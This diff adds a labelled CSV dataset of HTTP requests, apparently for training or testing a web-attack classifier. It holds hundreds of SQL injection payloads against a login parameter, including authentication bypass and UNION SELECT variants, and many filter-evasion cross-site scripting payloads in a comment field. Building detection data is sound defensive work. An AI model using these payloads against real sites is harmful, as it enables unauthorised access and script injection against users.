@@ -1,0 +1,746 @@
+request,label
+GET /login?user='-',1
+GET /login?user=' ',1
+GET /login?user='&',1
+GET /login?user='^',1
+GET /login?user='*',1
+GET /login?user=' or ''-',1
+GET /login?user=' or '' ',1
+GET /login?user=' or ''&',1
+GET /login?user=' or ''^',1
+GET /login?user=' or ''*',1
+"GET /login?user=""-""",1
+"GET /login?user="" """,1
+"GET /login?user=""&""",1
+"GET /login?user=""^""",1
+"GET /login?user=""*""",1
+"GET /login?user="" or """"-""",1
+"GET /login?user="" or """" """,1
+"GET /login?user="" or """"&""",1
+"GET /login?user="" or """"^""",1
+"GET /login?user="" or """"*""",1
+GET /login?user=or true--,1
+"GET /login?user="" or true--",1
+GET /login?user=' or true--,1
+"GET /login?user="") or true--",1
+GET /login?user=') or true--,1
+GET /login?user=' or 'x'='x,1
+GET /login?user=') or ('x')=('x,1
+GET /login?user=')) or (('x'))=(('x,1
+"GET /login?user="" or ""x""=""x",1
+"GET /login?user="") or (""x"")=(""x",1
+"GET /login?user="")) or ((""x""))=((""x",1
+GET /login?user=or 1=1,1
+GET /login?user=or 1=1--,1
+GET /login?user=or 1=1#,1
+GET /login?user=or 1=1/*,1
+GET /login?user=admin' --,1
+GET /login?user=admin' #,1
+GET /login?user=admin'/*,1
+GET /login?user=admin' or '1'='1,1
+GET /login?user=admin' or '1'='1'--,1
+GET /login?user=admin' or '1'='1'#,1
+GET /login?user=admin' or '1'='1'/*,1
+GET /login?user=admin'or 1=1 or ''=',1
+GET /login?user=admin' or 1=1,1
+GET /login?user=admin' or 1=1--,1
+GET /login?user=admin' or 1=1#,1
+GET /login?user=admin' or 1=1/*,1
+GET /login?user=admin') or ('1'='1,1
+GET /login?user=admin') or ('1'='1'--,1
+GET /login?user=admin') or ('1'='1'#,1
+GET /login?user=admin') or ('1'='1'/*,1
+GET /login?user=admin') or '1'='1,1
+GET /login?user=admin') or '1'='1'--,1
+GET /login?user=admin') or '1'='1'#,1
+GET /login?user=admin') or '1'='1'/*,1
+"GET /login?user=1234 ' AND 1=0 UNION ALL SELECT 'admin', '81dc9bdb52d04dc20036dbd8313ed055",1
+"GET /login?user=admin"" --",1
+"GET /login?user=admin"" #",1
+"GET /login?user=admin""/*",1
+"GET /login?user=admin"" or ""1""=""1",1
+"GET /login?user=admin"" or ""1""=""1""--",1
+"GET /login?user=admin"" or ""1""=""1""#",1
+"GET /login?user=admin"" or ""1""=""1""/*",1
+"GET /login?user=admin""or 1=1 or """"=""",1
+"GET /login?user=admin"" or 1=1",1
+"GET /login?user=admin"" or 1=1--",1
+"GET /login?user=admin"" or 1=1#",1
+"GET /login?user=admin"" or 1=1/*",1
+"GET /login?user=admin"") or (""1""=""1",1
+"GET /login?user=admin"") or (""1""=""1""--",1
+"GET /login?user=admin"") or (""1""=""1""#",1
+"GET /login?user=admin"") or (""1""=""1""/*",1
+"GET /login?user=admin"") or ""1""=""1",1
+"GET /login?user=admin"") or ""1""=""1""--",1
+"GET /login?user=admin"") or ""1""=""1""#",1
+"GET /login?user=admin"") or ""1""=""1""/*",1
+GET /login?user=1' or 1.e(1) or '1'='1,1
+"GET /login?user=1234 "" AND 1=0 UNION ALL SELECT ""admin"", ""81dc9bdb52d04dc20036dbd8313ed055",1
+"POST /comment?text=<script\x20type=""text/javascript"">javascript:alert(9535);</script>",2
+"POST /comment?text=<script\x3Etype=""text/javascript"">javascript:alert(7743);</script>",2
+"POST /comment?text=<script\x0Dtype=""text/javascript"">javascript:alert(7178);</script>",2
+"POST /comment?text=<script\x09type=""text/javascript"">javascript:alert(7449);</script>",2
+"POST /comment?text=<script\x0Ctype=""text/javascript"">javascript:alert(8711);</script>",2
+"POST /comment?text=<script\x2Ftype=""text/javascript"">javascript:alert(9847);</script>",2
+"POST /comment?text=<script\x0Atype=""text/javascript"">javascript:alert(3663);</script>",2
+"POST /comment?text='`""><\x3Cscript>javascript:alert(5917)</script>",2
+"POST /comment?text='`""><\x00script>javascript:alert(1598)</script>",2
+"POST /comment?text=<img src=1 href=1 onerror=""javascript:alert(4971)""></img>",2
+"POST /comment?text=<audio src=1 href=1 onerror=""javascript:alert(5920)""></audio>",2
+"POST /comment?text=<video src=1 href=1 onerror=""javascript:alert(8771)""></video>",2
+"POST /comment?text=<body src=1 href=1 onerror=""javascript:alert(7447)""></body>",2
+"POST /comment?text=<image src=1 href=1 onerror=""javascript:alert(3089)""></image>",2
+"POST /comment?text=<object src=1 href=1 onerror=""javascript:alert(6149)""></object>",2
+"POST /comment?text=<script src=1 href=1 onerror=""javascript:alert(9446)""></script>",2
+"POST /comment?text=<svg onResize svg onResize=""javascript:javascript:alert(1225)""></svg onResize>",2
+"POST /comment?text=<title onPropertyChange title onPropertyChange=""javascript:javascript:alert(5255)""></title onPropertyChange>",2
+"POST /comment?text=<iframe onLoad iframe onLoad=""javascript:javascript:alert(6800)""></iframe onLoad>",2
+"POST /comment?text=<body onMouseEnter body onMouseEnter=""javascript:javascript:alert(0431)""></body onMouseEnter>",2
+"POST /comment?text=<body onFocus body onFocus=""javascript:javascript:alert(4350)""></body onFocus>",2
+"POST /comment?text=<frameset onScroll frameset onScroll=""javascript:javascript:alert(6374)""></frameset onScroll>",2
+"POST /comment?text=<script onReadyStateChange script onReadyStateChange=""javascript:javascript:alert(1921)""></script onReadyStateChange>",2
+"POST /comment?text=<html onMouseUp html onMouseUp=""javascript:javascript:alert(7709)""></html onMouseUp>",2
+"POST /comment?text=<body onPropertyChange body onPropertyChange=""javascript:javascript:alert(8426)""></body onPropertyChange>",2
+"POST /comment?text=<svg onLoad svg onLoad=""javascript:javascript:alert(4906)""></svg onLoad>",2
+"POST /comment?text=<body onPageHide body onPageHide=""javascript:javascript:alert(0224)""></body onPageHide>",2
+"POST /comment?text=<body onMouseOver body onMouseOver=""javascript:javascript:alert(0687)""></body onMouseOver>",2
+"POST /comment?text=<body onUnload body onUnload=""javascript:javascript:alert(9420)""></body onUnload>",2
+"POST /comment?text=<body onLoad body onLoad=""javascript:javascript:alert(4710)""></body onLoad>",2
+"POST /comment?text=<bgsound onPropertyChange bgsound onPropertyChange=""javascript:javascript:alert(1517)""></bgsound onPropertyChange>",2
+"POST /comment?text=<html onMouseLeave html onMouseLeave=""javascript:javascript:alert(9734)""></html onMouseLeave>",2
+"POST /comment?text=<html onMouseWheel html onMouseWheel=""javascript:javascript:alert(2408)""></html onMouseWheel>",2
+"POST /comment?text=<style onLoad style onLoad=""javascript:javascript:alert(0828)""></style onLoad>",2
+"POST /comment?text=<iframe onReadyStateChange iframe onReadyStateChange=""javascript:javascript:alert(2236)""></iframe onReadyStateChange>",2
+"POST /comment?text=<body onPageShow body onPageShow=""javascript:javascript:alert(5797)""></body onPageShow>",2
+"POST /comment?text=<style onReadyStateChange style onReadyStateChange=""javascript:javascript:alert(9596)""></style onReadyStateChange>",2
+"POST /comment?text=<frameset onFocus frameset onFocus=""javascript:javascript:alert(8187)""></frameset onFocus>",2
+"POST /comment?text=<applet onError applet onError=""javascript:javascript:alert(9815)""></applet onError>",2
+"POST /comment?text=<marquee onStart marquee onStart=""javascript:javascript:alert(9723)""></marquee onStart>",2
+"POST /comment?text=<script onLoad script onLoad=""javascript:javascript:alert(8494)""></script onLoad>",2
+"POST /comment?text=<html onMouseOver html onMouseOver=""javascript:javascript:alert(4318)""></html onMouseOver>",2
+"POST /comment?text=<html onMouseEnter html onMouseEnter=""javascript:parent.javascript:alert(3087)""></html onMouseEnter>",2
+"POST /comment?text=<body onBeforeUnload body onBeforeUnload=""javascript:javascript:alert(1781)""></body onBeforeUnload>",2
+"POST /comment?text=<html onMouseDown html onMouseDown=""javascript:javascript:alert(7974)""></html onMouseDown>",2
+"POST /comment?text=<marquee onScroll marquee onScroll=""javascript:javascript:alert(3573)""></marquee onScroll>",2
+"POST /comment?text=<xml onPropertyChange xml onPropertyChange=""javascript:javascript:alert(4387)""></xml onPropertyChange>",2
+"POST /comment?text=<frameset onBlur frameset onBlur=""javascript:javascript:alert(4750)""></frameset onBlur>",2
+"POST /comment?text=<applet onReadyStateChange applet onReadyStateChange=""javascript:javascript:alert(1103)""></applet onReadyStateChange>",2
+"POST /comment?text=<svg onUnload svg onUnload=""javascript:javascript:alert(8161)""></svg onUnload>",2
+"POST /comment?text=<html onMouseOut html onMouseOut=""javascript:javascript:alert(9460)""></html onMouseOut>",2
+"POST /comment?text=<body onMouseMove body onMouseMove=""javascript:javascript:alert(9588)""></body onMouseMove>",2
+"POST /comment?text=<body onResize body onResize=""javascript:javascript:alert(6836)""></body onResize>",2
+"POST /comment?text=<object onError object onError=""javascript:javascript:alert(5105)""></object onError>",2
+"POST /comment?text=<body onPopState body onPopState=""javascript:javascript:alert(2612)""></body onPopState>",2
+"POST /comment?text=<html onMouseMove html onMouseMove=""javascript:javascript:alert(6275)""></html onMouseMove>",2
+"POST /comment?text=<applet onreadystatechange applet onreadystatechange=""javascript:javascript:alert(9760)""></applet onreadystatechange>",2
+"POST /comment?text=<body onpagehide body onpagehide=""javascript:javascript:alert(9591)""></body onpagehide>",2
+"POST /comment?text=<svg onunload svg onunload=""javascript:javascript:alert(4622)""></svg onunload>",2
+"POST /comment?text=<applet onerror applet onerror=""javascript:javascript:alert(6823)""></applet onerror>",2
+"POST /comment?text=<body onkeyup body onkeyup=""javascript:javascript:alert(3112)""></body onkeyup>",2
+"POST /comment?text=<body onunload body onunload=""javascript:javascript:alert(1332)""></body onunload>",2
+"POST /comment?text=<iframe onload iframe onload=""javascript:javascript:alert(7934)""></iframe onload>",2
+"POST /comment?text=<body onload body onload=""javascript:javascript:alert(8185)""></body onload>",2
+"POST /comment?text=<html onmouseover html onmouseover=""javascript:javascript:alert(9408)""></html onmouseover>",2
+"POST /comment?text=<object onbeforeload object onbeforeload=""javascript:javascript:alert(1676)""></object onbeforeload>",2
+"POST /comment?text=<body onbeforeunload body onbeforeunload=""javascript:javascript:alert(8765)""></body onbeforeunload>",2
+"POST /comment?text=<body onfocus body onfocus=""javascript:javascript:alert(7430)""></body onfocus>",2
+"POST /comment?text=<body onkeydown body onkeydown=""javascript:javascript:alert(6333)""></body onkeydown>",2
+"POST /comment?text=<iframe onbeforeload iframe onbeforeload=""javascript:javascript:alert(8273)""></iframe onbeforeload>",2
+"POST /comment?text=<iframe src iframe src=""javascript:javascript:alert(4353)""></iframe src>",2
+"POST /comment?text=<svg onload svg onload=""javascript:javascript:alert(7609)""></svg onload>",2
+"POST /comment?text=<html onmousemove html onmousemove=""javascript:javascript:alert(2138)""></html onmousemove>",2
+"POST /comment?text=<body onblur body onblur=""javascript:javascript:alert(6861)""></body onblur>",2
+POST /comment?text=\x3Cscript>javascript:alert(4448)</script>,2
+"POST /comment?text='""`><script>/* *\x2Fjavascript:alert(8756)// */</script>",2
+POST /comment?text=<script>javascript:alert(6063)</script\x0D,2
+POST /comment?text=<script>javascript:alert(9285)</script\x0A,2
+POST /comment?text=<script>javascript:alert(9764)</script\x0B,2
+"POST /comment?text=<script charset=""\x22>javascript:alert(0624)</script>",2
+POST /comment?text=<!--\x3E<img src=xxx:x onerror=javascript:alert(8272)> -->,2
+POST /comment?text=--><!-- ---> <img src=xxx:x onerror=javascript:alert(7730)> -->,2
+POST /comment?text=--><!-- --\x00> <img src=xxx:x onerror=javascript:alert(1856)> -->,2
+POST /comment?text=--><!-- --\x21> <img src=xxx:x onerror=javascript:alert(2667)> -->,2
+POST /comment?text=--><!-- --\x3E> <img src=xxx:x onerror=javascript:alert(3261)> -->,2
+"POST /comment?text=`""'><img src='#\x27 onerror=javascript:alert(9690)>",2
+"POST /comment?text=<a href=""javascript\x3Ajavascript:alert(1812)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=""'`><p><svg><script>a='hello\x27;javascript:alert(0017)//';</script></p>",2
+"POST /comment?text=<a href=""javas\x00cript:javascript:alert(3197)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x07cript:javascript:alert(8249)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x0Dcript:javascript:alert(5613)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x0Acript:javascript:alert(9124)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x08cript:javascript:alert(5377)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x02cript:javascript:alert(8130)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x03cript:javascript:alert(5062)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x04cript:javascript:alert(3471)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x01cript:javascript:alert(4927)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x05cript:javascript:alert(2170)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x0Bcript:javascript:alert(1505)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x09cript:javascript:alert(2104)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x06cript:javascript:alert(5943)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javas\x0Ccript:javascript:alert(6872)"" id=""fuzzelement1"">test</a>",2
+POST /comment?text=<script>/* *\x2A/javascript:alert(5910)// */</script>,2
+POST /comment?text=<script>/* *\x00/javascript:alert(4590)// */</script>,2
+"POST /comment?text=<style></style\x3E<img src=""about:blank"" onerror=javascript:alert(2807)//></style>",2
+"POST /comment?text=<style></style\x0D<img src=""about:blank"" onerror=javascript:alert(1666)//></style>",2
+"POST /comment?text=<style></style\x09<img src=""about:blank"" onerror=javascript:alert(2679)//></style>",2
+"POST /comment?text=<style></style\x20<img src=""about:blank"" onerror=javascript:alert(1779)//></style>",2
+"POST /comment?text=<style></style\x0A<img src=""about:blank"" onerror=javascript:alert(5277)//></style>",2
+"POST /comment?text=""'`>ABC<div style=""font-family:'foo'\x7Dx:expression(javascript:alert(6153);/*';"">DEF",2
+"POST /comment?text=""'`>ABC<div style=""font-family:'foo'\x3Bx:expression(javascript:alert(6966);/*';"">DEF",2
+"POST /comment?text=<script>if(""x\\xE1\x96\x89"".length==2) { javascript:alert(0670);}</script>",2
+"POST /comment?text=<script>if(""x\\xE0\xB9\x92"".length==2) { javascript:alert(8897);}</script>",2
+"POST /comment?text=<script>if(""x\\xEE\xA9\x93"".length==2) { javascript:alert(6267);}</script>",2
+"POST /comment?text='`""><\x3Cscript>javascript:alert(6149)</script>",2
+"POST /comment?text='`""><\x00script>javascript:alert(1031)</script>",2
+"POST /comment?text=""'`><\x3Cimg src=xxx:x onerror=javascript:alert(0895)>",2
+"POST /comment?text=""'`><\x00img src=xxx:x onerror=javascript:alert(3148)>",2
+"POST /comment?text=<script src=""data:text/plain\x2Cjavascript:alert(0149)""></script>",2
+"POST /comment?text=<script src=""data:\xD4\x8F,javascript:alert(6875)""></script>",2
+"POST /comment?text=<script src=""data:\xE0\xA4\x98,javascript:alert(8943)""></script>",2
+"POST /comment?text=<script src=""data:\xCB\x8F,javascript:alert(8810)""></script>",2
+"POST /comment?text=<script\x20type=""text/javascript"">javascript:alert(5176);</script>",2
+"POST /comment?text=<script\x3Etype=""text/javascript"">javascript:alert(2468);</script>",2
+"POST /comment?text=<script\x0Dtype=""text/javascript"">javascript:alert(4884);</script>",2
+"POST /comment?text=<script\x09type=""text/javascript"">javascript:alert(9200);</script>",2
+"POST /comment?text=<script\x0Ctype=""text/javascript"">javascript:alert(4348);</script>",2
+"POST /comment?text=<script\x2Ftype=""text/javascript"">javascript:alert(9278);</script>",2
+"POST /comment?text=<script\x0Atype=""text/javascript"">javascript:alert(1667);</script>",2
+"POST /comment?text=ABC<div style=""x\x3Aexpression(javascript:alert(9334)"">DEF",2
+"POST /comment?text=ABC<div style=""x:expression\x5C(javascript:alert(2703)"">DEF",2
+"POST /comment?text=ABC<div style=""x:expression\x00(javascript:alert(7407)"">DEF",2
+"POST /comment?text=ABC<div style=""x:exp\x00ression(javascript:alert(0502)"">DEF",2
+"POST /comment?text=ABC<div style=""x:exp\x5Cression(javascript:alert(4188)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x0Aexpression(javascript:alert(5306)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x09expression(javascript:alert(0926)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE3\x80\x80expression(javascript:alert(5896)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x84expression(javascript:alert(3110)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xC2\xA0expression(javascript:alert(4285)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x80expression(javascript:alert(3542)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x8Aexpression(javascript:alert(4543)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x0Dexpression(javascript:alert(4501)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x0Cexpression(javascript:alert(6599)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x87expression(javascript:alert(1165)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xEF\xBB\xBFexpression(javascript:alert(4961)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x20expression(javascript:alert(5759)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x88expression(javascript:alert(9348)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x00expression(javascript:alert(7628)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x8Bexpression(javascript:alert(9040)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x86expression(javascript:alert(8003)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x85expression(javascript:alert(3844)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x82expression(javascript:alert(3140)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\x0Bexpression(javascript:alert(2169)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x81expression(javascript:alert(4086)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x83expression(javascript:alert(9910)"">DEF",2
+"POST /comment?text=ABC<div style=""x:\xE2\x80\x89expression(javascript:alert(4951)"">DEF",2
+"POST /comment?text=<a href=""\x0Bjavascript:javascript:alert(6928)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x0Fjavascript:javascript:alert(2828)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xC2\xA0javascript:javascript:alert(2762)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x05javascript:javascript:alert(8115)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE1\xA0\x8Ejavascript:javascript:alert(0260)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x18javascript:javascript:alert(8404)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x11javascript:javascript:alert(2913)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x88javascript:javascript:alert(6186)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x89javascript:javascript:alert(7419)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x80javascript:javascript:alert(7838)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x17javascript:javascript:alert(8204)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x03javascript:javascript:alert(4212)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x0Ejavascript:javascript:alert(1930)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x1Ajavascript:javascript:alert(5770)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x00javascript:javascript:alert(5992)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x10javascript:javascript:alert(7391)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x82javascript:javascript:alert(8231)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x20javascript:javascript:alert(0743)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x13javascript:javascript:alert(0676)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x09javascript:javascript:alert(2567)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x8Ajavascript:javascript:alert(3134)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x14javascript:javascript:alert(0155)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x19javascript:javascript:alert(4041)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\xAFjavascript:javascript:alert(2141)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x1Fjavascript:javascript:alert(3690)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x81javascript:javascript:alert(8888)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x1Djavascript:javascript:alert(7241)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x87javascript:javascript:alert(1969)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x07javascript:javascript:alert(5238)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE1\x9A\x80javascript:javascript:alert(8293)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x83javascript:javascript:alert(4112)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x04javascript:javascript:alert(3228)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x01javascript:javascript:alert(2777)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x08javascript:javascript:alert(6145)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x84javascript:javascript:alert(5741)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x86javascript:javascript:alert(0687)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE3\x80\x80javascript:javascript:alert(3574)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x12javascript:javascript:alert(4586)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x0Djavascript:javascript:alert(9402)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x0Ajavascript:javascript:alert(3231)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x0Cjavascript:javascript:alert(7355)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x15javascript:javascript:alert(0205)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\xA8javascript:javascript:alert(9925)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x16javascript:javascript:alert(8897)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x02javascript:javascript:alert(6372)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x1Bjavascript:javascript:alert(8229)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x06javascript:javascript:alert(4589)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\xA9javascript:javascript:alert(9596)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x80\x85javascript:javascript:alert(9704)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x1Ejavascript:javascript:alert(2026)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\xE2\x81\x9Fjavascript:javascript:alert(9321)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""\x1Cjavascript:javascript:alert(3943)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javascript\x00:javascript:alert(0153)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javascript\x3A:javascript:alert(1439)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javascript\x09:javascript:alert(1397)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javascript\x0D:javascript:alert(0179)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=<a href=""javascript\x0A:javascript:alert(4517)"" id=""fuzzelement1"">test</a>",2
+"POST /comment?text=`""'><img src=xxx:x \x0Aonerror=javascript:alert(6124)>",2
+"POST /comment?text=`""'><img src=xxx:x \x22onerror=javascript:alert(6701)>",2
+"POST /comment?text=`""'><img src=xxx:x \x0Bonerror=javascript:alert(5601)>",2
+"POST /comment?text=`""'><img src=xxx:x \x0Donerror=javascript:alert(3902)>",2
+"POST /comment?text=`""'><img src=xxx:x \x2Fonerror=javascript:alert(2873)>",2
+"POST /comment?text=`""'><img src=xxx:x \x09onerror=javascript:alert(5013)>",2
+"POST /comment?text=`""'><img src=xxx:x \x0Conerror=javascript:alert(7465)>",2
+"POST /comment?text=`""'><img src=xxx:x \x00onerror=javascript:alert(3730)>",2
+"POST /comment?text=`""'><img src=xxx:x \x27onerror=javascript:alert(9088)>",2
+"POST /comment?text=`""'><img src=xxx:x \x20onerror=javascript:alert(4409)>",2
+"POST /comment?text=""`'><script>\x3Bjavascript:alert(0882)</script>",2
+"POST /comment?text=""`'><script>\x0Djavascript:alert(7364)</script>",2
+"POST /comment?text=""`'><script>\xEF\xBB\xBFjavascript:alert(8282)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x81javascript:alert(3913)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x84javascript:alert(6947)</script>",2
+"POST /comment?text=""`'><script>\xE3\x80\x80javascript:alert(4334)</script>",2
+"POST /comment?text=""`'><script>\x09javascript:alert(9043)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x89javascript:alert(8844)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x85javascript:alert(6524)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x88javascript:alert(8107)</script>",2
+"POST /comment?text=""`'><script>\x00javascript:alert(5358)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\xA8javascript:alert(6025)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x8Ajavascript:alert(6406)</script>",2
+"POST /comment?text=""`'><script>\xE1\x9A\x80javascript:alert(9116)</script>",2
+"POST /comment?text=""`'><script>\x0Cjavascript:alert(4925)</script>",2
+"POST /comment?text=""`'><script>\x2Bjavascript:alert(1170)</script>",2
+"POST /comment?text=""`'><script>\xF0\x90\x96\x9Ajavascript:alert(5118)</script>",2
+"POST /comment?text=""`'><script>-javascript:alert(8887)</script>",2
+"POST /comment?text=""`'><script>\x0Ajavascript:alert(2855)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\xAFjavascript:alert(6931)</script>",2
+"POST /comment?text=""`'><script>\x7Ejavascript:alert(1992)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x87javascript:alert(7616)</script>",2
+"POST /comment?text=""`'><script>\xE2\x81\x9Fjavascript:alert(1456)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\xA9javascript:alert(5364)</script>",2
+"POST /comment?text=""`'><script>\xC2\x85javascript:alert(8562)</script>",2
+"POST /comment?text=""`'><script>\xEF\xBF\xAEjavascript:alert(9603)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x83javascript:alert(4045)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x8Bjavascript:alert(0166)</script>",2
+"POST /comment?text=""`'><script>\xEF\xBF\xBEjavascript:alert(5381)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x80javascript:alert(9348)</script>",2
+"POST /comment?text=""`'><script>\x21javascript:alert(0701)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x82javascript:alert(5360)</script>",2
+"POST /comment?text=""`'><script>\xE2\x80\x86javascript:alert(0793)</script>",2
+"POST /comment?text=""`'><script>\xE1\xA0\x8Ejavascript:alert(6168)</script>",2
+"POST /comment?text=""`'><script>\x0Bjavascript:alert(0186)</script>",2
+"POST /comment?text=""`'><script>\x20javascript:alert(6753)</script>",2
+"POST /comment?text=""`'><script>\xC2\xA0javascript:alert(2552)</script>",2
+"POST /comment?text=""/><img/onerror=\x0Bjavascript:alert(2193)\x0Bsrc=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x22javascript:alert(0795)\x22src=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x09javascript:alert(7428)\x09src=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x27javascript:alert(5226)\x27src=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x0Ajavascript:alert(2341)\x0Asrc=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x0Cjavascript:alert(2770)\x0Csrc=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x0Djavascript:alert(6181)\x0Dsrc=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x60javascript:alert(5677)\x60src=xxx:x />",2
+"POST /comment?text=""/><img/onerror=\x20javascript:alert(1485)\x20src=xxx:x />",2
+POST /comment?text=<script\x2F>javascript:alert(5324)</script>,2
+POST /comment?text=<script\x20>javascript:alert(8352)</script>,2
+POST /comment?text=<script\x0D>javascript:alert(7531)</script>,2
+POST /comment?text=<script\x0A>javascript:alert(1566)</script>,2
